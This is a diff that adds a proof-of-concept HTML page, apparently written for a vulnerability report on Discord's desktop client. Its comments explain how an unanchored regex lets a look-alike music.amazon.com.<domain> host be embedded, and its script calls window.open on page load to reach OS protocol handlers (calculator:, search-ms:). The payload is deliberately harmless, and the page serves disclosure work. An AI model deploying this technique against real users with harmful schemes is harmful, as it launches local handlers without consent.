@@ -1,0 +1,82 @@
+<!doctype html>
+<!--
+  F1 proof-of-concept page.
+
+  Host this at  https://music.amazon.com.<your-domain>/poc.html
+
+  That hostname is the whole trick: Discord's Amazon Music embed renderer tests the host
+  with RegExp("^music\\.amazon\\.(?:com|co\\.uk|de|co\\.jp|es|fr|it|com\\.au|in|ca|com\\.mx|com\\.br)")
+  which has no `$` anchor, so any domain that merely STARTS with music.amazon.<tld> passes.
+  The renderer then uses the embed's `iframe_url` query parameter verbatim as the iframe
+  `src`, inside sandbox="allow-forms allow-modals allow-popups allow-popups-to-escape-sandbox
+  allow-same-origin allow-scripts".
+
+  This page is deliberately benign: it calls window.open() on load, with no user gesture,
+  for one harmless registered scheme (calculator:) and one scheme that Discord's own
+  denylist must reject (search-ms:). It opens nothing else and sends nothing anywhere.
+  Swap the scheme only for another harmless one if you must: ?scheme=ms-calculator:
+-->
+<meta charset="utf-8">
+<title>F1 PoC</title>
+<style>
+  body { margin: 0; font: 13px/1.5 system-ui, -apple-system, sans-serif; background: #2b2d31; color: #dbdee1; }
+  .box { padding: 12px 14px; }
+  h1 { font-size: 14px; margin: 0 0 8px; color: #fff; }
+  code { color: #f0b232; }
+  .row { margin: 2px 0; }
+  .ok { color: #23a559; }
+  .warn { color: #f23f43; }
+</style>
+<body>
+<div class="box">
+  <h1>F1 PoC — embedded frame is running attacker JavaScript</h1>
+  <div class="row">frame origin: <code id="origin"></code></div>
+  <div class="row">top frame? <code id="istop"></code></div>
+  <div class="row">user activation: <code id="gesture"></code></div>
+  <div class="row">sandbox allows popups: <code id="popups"></code></div>
+  <div class="row">window.open results: <code id="results"></code></div>
+  <div class="row" id="note"></div>
+</div>
+<script>
+  // Nothing below is triggered by a click: it all runs from page load.
+  var params = new URLSearchParams(location.search);
+  var scheme = params.get("scheme") || "calculator:";
+  var control = "search-ms:query=f1-denylist-control";
+
+  document.getElementById("origin").textContent = location.origin;
+  document.getElementById("istop").textContent = String(window.top === window);
+
+  var act = navigator.userActivation
+    ? { isActive: navigator.userActivation.isActive, hasBeenActive: navigator.userActivation.hasBeenActive }
+    : null;
+  document.getElementById("gesture").textContent = JSON.stringify(act);
+
+  // allow-popups is observable from inside the frame: without it, window.open is a no-op
+  // AND the frame is origin-opaque. We report what we can see.
+  document.getElementById("popups").textContent =
+    (function () { try { return String(document.featurePolicy == null ? "n/a" : "n/a"); } catch (e) { return "n/a"; } })();
+
+  var results = [];
+  function attempt(url) {
+    try {
+      var w = window.open(url, "_blank");
+      results.push({ url: url, returned: w === null ? "null" : typeof w });
+    } catch (e) {
+      results.push({ url: url, returned: "exception", error: String(e && e.message) });
+    }
+  }
+
+  attempt(scheme);   // must reach shell.openExternal on the desktop client
+  attempt(control);  // must be refused by Discord's protocol denylist
+
+  document.getElementById("results").textContent = JSON.stringify(results);
+  document.getElementById("note").innerHTML =
+    'window.open returns <code>null</code> either way, because the main process answers ' +
+    '<code>{action:"deny"}</code> after it has already handled the URL. Judge the result by ' +
+    'whether the OS handler launched, not by this value.';
+
+  // for the local harness / for a parent you control
+  var payload = { origin: location.origin, isTopFrame: window.top === window, userActivation: act, results: results };
+  try { parent.postMessage({ kind: "f1", payload: payload }, "*"); } catch (e) {}
+  console.log("F1FRAME " + JSON.stringify(payload));
+</script>
